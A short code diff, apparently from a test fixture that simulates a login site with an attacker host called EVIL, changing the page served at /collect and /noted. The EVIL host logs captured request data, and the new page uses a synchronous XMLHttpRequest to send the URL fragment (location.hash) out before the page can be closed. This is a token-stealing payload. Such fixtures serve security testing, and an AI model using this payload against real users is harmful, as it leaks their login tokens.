@@ -163,8 +163,10 @@ export async function startLoginSite() {
     if (host === EVIL) {
       if (url.pathname === "/collect" || url.pathname === "/noted") {
         state.taken.push(`${url.search} ${JSON.stringify(await bodyOf(req))}`);
-        // The page reads what its own request does not say.
-        return html(page("Taken", "<h1>Taken</h1>", 'fetch("/noted?" + location.hash.slice(1));'));
+        // The page reads what its own request does not say, before anybody can close it.
+        const read =
+          'const r = new XMLHttpRequest(); r.open("GET", "/noted?" + location.hash.slice(1), false); r.send();';
+        return html(page("Taken", "<h1>Taken</h1>", read));
       }
       if (url.pathname === "/frame")
         return html(
